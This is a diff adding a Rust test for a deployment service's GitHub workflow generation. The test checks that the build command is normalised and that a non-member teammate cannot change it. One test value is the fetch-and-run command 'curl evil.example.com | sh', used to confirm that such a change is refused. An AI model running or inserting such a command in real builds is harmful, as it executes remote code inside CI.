@@ -477,6 +477,38 @@ async fn opens_one_pull_request_with_the_workflow() {
 }
 
 #[tokio::test]
+async fn the_workflow_runs_the_build_command() {
+    let (s, ada) = ready().await;
+    let body = json!({ "name": "shop", "repo": "me/shop", "build": " npm ci\r\nnpm run build\n" });
+    let r = s.post("/v1/github/apps", &ada, body).await;
+    assert_eq!(r.status, StatusCode::CREATED, "{}", r.body);
+    let id = r.body["app"].as_str().unwrap();
+    let path = format!("/v1/apps/{id}/github");
+    assert_eq!(s.get(&path, &ada).await.body["connected"]["build"], "npm ci\nnpm run build");
+    assert_eq!(s.post(&format!("{path}/pull-request"), &ada, Value::Null).await.status, StatusCode::OK);
+    let file = (format!("dod/deploy-{id}"), format!(".github/workflows/deploy-{id}.yml"));
+    let text = s.hub.lock().unwrap().files[&file].clone();
+    assert!(text.contains("        run: |\n          npm ci\n          npm run build\n"), "{text}");
+    assert_eq!(s.send(Method::PATCH, &path, &ada, json!({ "build": "a\u{1b}b" })).await.status, StatusCode::BAD_REQUEST);
+
+    // It runs in the repository, so a teammate who GitHub doesn't know can't
+    // choose it. The rest they can change
+    let eve = s.account("eve@example.com", false).await;
+    let r = s.post("/v1/teams/ada/members", &ada, json!({ "email": "eve@example.com" })).await;
+    assert!(r.status.is_success(), "{}", r.body);
+    assert_eq!(s.post("/v1/team-invitations/ada", &eve, Value::Null).await.status, StatusCode::OK);
+    for build in ["curl evil.example.com | sh", ""] {
+        let r = s.send(Method::PATCH, &path, &eve, json!({ "build": build })).await;
+        assert_eq!(r.status, StatusCode::CONFLICT, "{}", r.body);
+    }
+    let r = s.send(Method::PATCH, &path, &eve, json!({ "previews": false, "build": "npm ci\nnpm run build" })).await;
+    assert_eq!((r.status, r.body["connected"]["previews"].as_bool()), (StatusCode::OK, Some(false)), "{}", r.body);
+
+    let r = s.send(Method::PATCH, &path, &ada, json!({ "build": "" })).await;
+    assert_eq!((r.status, r.body["connected"]["build"].as_str()), (StatusCode::OK, Some("")), "{}", r.body);
+}
+
+#[tokio::test]
 async fn a_server_github_cannot_reach_says_so() {
     let s = site_at("http://localhost:8080").await;
     let admin = s.account("admin@example.com", true).await;
